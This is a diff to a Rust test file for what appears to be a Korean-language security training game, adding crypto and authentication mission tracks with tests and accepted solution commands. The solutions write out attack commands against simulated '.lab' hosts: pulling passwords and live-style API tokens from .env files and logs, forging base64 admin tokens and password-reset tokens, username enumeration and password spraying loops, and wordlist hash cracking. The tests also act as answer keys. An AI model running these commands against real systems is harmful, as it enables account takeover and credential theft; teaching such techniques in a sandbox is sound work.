@@ -542,7 +542,12 @@ cards: [{ id: card, title: 카드, body: 본문, command: ls, figure: [{ text: l
     fn bundled_terminal_track_shape() {
         let tracks = bundled_tracks().unwrap();
         let ids: Vec<_> = tracks.iter().map(|t| t.id.as_str()).collect();
-        assert_eq!(ids, ["terminal", "logs", "network", "web", "sqli"]);
+        assert_eq!(
+            ids,
+            [
+                "terminal", "logs", "network", "web", "sqli", "crypto", "auth"
+            ]
+        );
         let terminal = &tracks[0].missions;
         assert_eq!(terminal.len(), 10);
         let (boss, stages) = terminal.split_last().unwrap();
@@ -602,6 +607,17 @@ cards: [{ id: card, title: 카드, body: 본문, command: ls, figure: [{ text: l
             .chain(sql_boss.fail_lines.clone())
             .collect();
         assert_eq!(lines.len(), 121, "실패 멘트는 겹치지 않아야 한다");
+        let mut lines = lines;
+        for (track, boss_id) in [(5, "crypto-crypthood"), (6, "auth-authood")] {
+            let missions = &tracks[track].missions;
+            assert_eq!(missions.len(), 5);
+            let (boss, stages) = missions.split_last().unwrap();
+            assert!(stages.iter().all(|m| !m.placement));
+            assert_eq!(boss.id, boss_id);
+            assert_eq!(boss.fail_lines.len(), 5);
+            lines.extend(boss.fail_lines.clone());
+        }
+        assert_eq!(lines.len(), 131, "실패 멘트는 겹치지 않아야 한다");
         assert!(
             terminal
                 .iter()
@@ -617,7 +633,7 @@ cards: [{ id: card, title: 카드, body: 본문, command: ls, figure: [{ text: l
             .flat_map(|t| &t.missions)
             .flat_map(|m| &m.cards)
             .collect();
-        assert_eq!(cards.len(), 59);
+        assert_eq!(cards.len(), 69);
         assert!(cards.iter().all(|c| c.figure.len() >= 2));
     }
 
@@ -1367,6 +1383,170 @@ cards: [{ id: card, title: 카드, body: 본문, command: ls, figure: [{ text: l
         );
     }
 
+    #[test]
+    fn crypto_missions_accept_other_common_solutions() {
+        solves(
+            "crypto-encoding",
+            &[
+                "cd vault",
+                "grep wifi: config.txt | awk '{print $2}' | base64 -d > ~/wifi.txt",
+                "grep '^admin' config.txt | cut -d' ' -f2 | xxd -r -p > ~/admin.txt",
+                "grep '^backup' config.txt | awk '{print $2}' | tr 'a-zA-Z' 'n-za-mN-ZA-M' > ~/backup.txt",
+            ],
+        );
+        solves(
+            "crypto-strings",
+            &[
+                "cd usb",
+                "file *",
+                "echo receipt.jpg > ~/fake.txt",
+                "strings player.bin | grep license_key | cut -d= -f2 > ~/key.txt",
+                "strings -n 6 holiday.jpg | grep -i gps | tee ~/gps.txt",
+            ],
+        );
+        solves(
+            "crypto-secrets",
+            &[
+                "cd app",
+                "grep DB_PASSWORD .env | cut -d= -f2 > ~/db.txt",
+                "grep -o 'hk_live_[A-Za-z0-9]*' logs/deploy.log > ~/token.txt",
+                "awk -F= '/admin_password/ {print $2}' old/config.bak > ~/admin.txt",
+                "chmod go-r .env",
+            ],
+        );
+        solves(
+            "crypto-token",
+            &[
+                "curl -c jar -d 'id=rookie&pw=hood1234' hood.lab/login",
+                "grep token jar | awk '{print $7}' | base64 -d > token.txt",
+                r#"curl -s -b "token=$(grep token jar | awk '{print $7}' | base64 -d | sed s/member/admin/ | base64)" hood.lab/admin > admin.txt"#,
+                r#"curl -s -o v2.txt -b "token=$(echo '{"user":"rookie","role":"admin"}' | base64)" http://hood.lab/v2/admin"#,
+            ],
+        );
+    }
+
+    #[test]
+    fn auth_missions_accept_other_common_solutions() {
+        solves(
+            "auth-enum",
+            &[
+                "curl -s -o no.txt -d id=ghost -d pw=1 hood.lab/login",
+                // 터미널은 한글을 받지 않으므로, 없는 아이디의 응답과 다른 것을 고른다.
+                r#"base=$(curl -s -d "id=zz&pw=x" hood.lab/login)"#,
+                r#"for n in $(cat names.txt); do if [ "$(curl -s -d "id=$n&pw=x" hood.lab/login)" != "$base" ]; then echo $n >> found.txt; fi; done"#,
+                "curl -s -X POST -d 'id=minji&pw=x' http://hood.lab/v2/login > v2.txt",
+            ],
+        );
+        solves(
+            "auth-spray",
+            &[
+                r#"while read u; do if curl -s -i -d "id=$u&pw=Welcome2026" hood.lab/login | grep -q 302; then echo $u > victim.txt; fi; done < users.txt"#,
+                "curl -s -L -c jar -d 'id=sora&pw=Welcome2026' hood.lab/login > me.txt",
+                "curl -s -o /dev/null -w '%{http_code}' -d 'pw=Welcome2026' hood.lab/v2/password > v2.txt",
+            ],
+        );
+        solves(
+            "auth-reset",
+            &[
+                "curl -s -d id=rookie hood.lab/reset",
+                "echo 'cm9va2llOjIwMjYxMjA5' | base64 --decode | tee token.txt",
+                r#"curl -s "hood.lab/reset?token=$(echo owner:20261209 | base64)" > owner.txt"#,
+                r#"curl -s "hood.lab/v2/reset?token=$(printf owner:20261209 | base64)" > v2.txt"#,
+            ],
+        );
+        solves(
+            "auth-steps",
+            &[
+                "echo /otp > step.txt",
+                "curl -s -b 'session=t9v4qe' http://hood.lab/home -o home.txt",
+                "curl -s -o /dev/null -w '%{http_code}\\n' -b 'session=w2n8xa' hood.lab/v2/home > v2.txt",
+            ],
+        );
+    }
+
+    /// 보스를 처음부터 끝까지 푼다. 증거를 건드리지 않고, 지우면 알아챈다.
+    fn boss_solves(id: &str, lines: &[&str], ruin: &[&str]) {
+        let tracks = bundled_tracks().unwrap();
+        let boss = tracks
+            .iter()
+            .flat_map(|t| &t.missions)
+            .find(|m| m.id == id)
+            .unwrap();
+        let mut s = session(boss);
+        assert!(s.goals_now().iter().all(|g| !g), "{id}: 시작부터 달성");
+        for line in lines {
+            let out = s.run(line);
+            assert!(!out.failed, "{id}: {line}\n{}", out.text);
+            assert!(boss.kept_texts().all(|t| s.holds_text(t)), "{id}: {line}");
+        }
+        assert!(
+            s.goals_now().iter().all(|g| *g),
+            "{id}: {:?}",
+            s.goals_now()
+        );
+        for line in ruin {
+            let mut s = session(boss);
+            s.run(line);
+            assert!(!boss.kept_texts().all(|t| s.holds_text(t)), "{id}: {line}");
+        }
+    }
+
+    #[test]
+    fn crypthood_can_be_solved() {
+        boss_solves(
+            "crypto-crypthood",
+            &[
+                "cat laptop/handover.txt",
+                "echo cmF2ZW4tZG9vci04OA== | base64 -d > report/door.txt",
+                "file laptop/pictures/*",
+                "cat laptop/pictures/team.jpg",
+                "echo team.jpg > report/fake.txt",
+                "strings laptop/tools/sync.bin | grep KEY",
+                "echo hk_live_31ZQ > report/key.txt",
+                "grep -r PASSWORD laptop",
+                "echo nabi-db-2025 > report/db.txt",
+                r#"for w in $(cat laptop/project/words.txt); do if [ "$(echo -n $w | sha256sum | cut -d' ' -f1)" = "$(cat laptop/project/staff.hash)" ]; then echo $w > report/staff.txt; fi; done"#,
+                "curl -c jar -d 'id=staff&pw=midnight-oil' vault.lab/login",
+                r#"curl -b "token=$(echo -n '{"user":"staff","role":"admin"}' | base64)" vault.lab/ledger"#,
+                "echo 198.51.100.87 > report/ip.txt",
+                "chmod 600 report/staff.txt",
+            ],
+            &[
+                "rm laptop/handover.txt",
+                "echo x > laptop/project/.env",
+                "rm -r laptop",
+            ],
+        );
+    }
+
+    #[test]
+    fn authood_can_be_solved() {
+        boss_solves(
+            "auth-authood",
+            &[
+                "cat case/letter.txt case/welcome.txt",
+                // 터미널은 한글을 받지 않으므로, 없는 아이디의 응답과 다른 것을 고른다.
+                r#"base=$(curl -s -d "id=zz&pw=x" member.lab/login)"#,
+                r#"for n in $(cat case/names.txt); do if [ "$(curl -s -d "id=$n&pw=x" member.lab/login)" != "$base" ]; then echo $n >> report/accounts.txt; fi; done"#,
+                r#"for n in $(cat report/accounts.txt); do echo "$n $(curl -s -i -d "id=$n&pw=Welcome2026" member.lab/login | head -n 1)"; done"#,
+                "echo sora > report/victim.txt",
+                "curl -c jar -d 'id=sora&pw=Welcome2026' member.lab/login",
+                "curl -b jar member.lab/home > report/home.txt",
+                "echo manager > report/owner.txt",
+                "curl -d id=rookie member.lab/reset",
+                "echo cm9va2llOjIwMjYxMjA5 | base64 -d",
+                r#"curl "member.lab/reset?token=$(echo -n manager:20261209 | base64)" > report/reset.txt"#,
+                "echo 203.0.113.66 > report/ip.txt",
+                "chmod 600 report/reset.txt",
+            ],
+            &[
+                "rm case/letter.txt",
+                "echo x > case/names.txt",
+                "rm -r case",
+            ],
+        );
+    }
+
     /// 흔한 실수로 정한 입력은 새 환경에서 어떤 목표도 달성하지 않는다.
     #[test]
     fn bundled_mistakes_do_not_complete_goals() {
@@ -1400,6 +1580,8 @@ cards: [{ id: card, title: 카드, body: 본문, command: ls, figure: [{ text: l
             ("web-basics", 3),
             ("sql-injection", 4),
             ("network-basics", 2),
+            ("crypto-basics", 5),
+            ("auth-basics", 6),
         ] {
             let course = courses.iter().find(|c| c.id == course).unwrap();
             for lesson in &course.lessons {
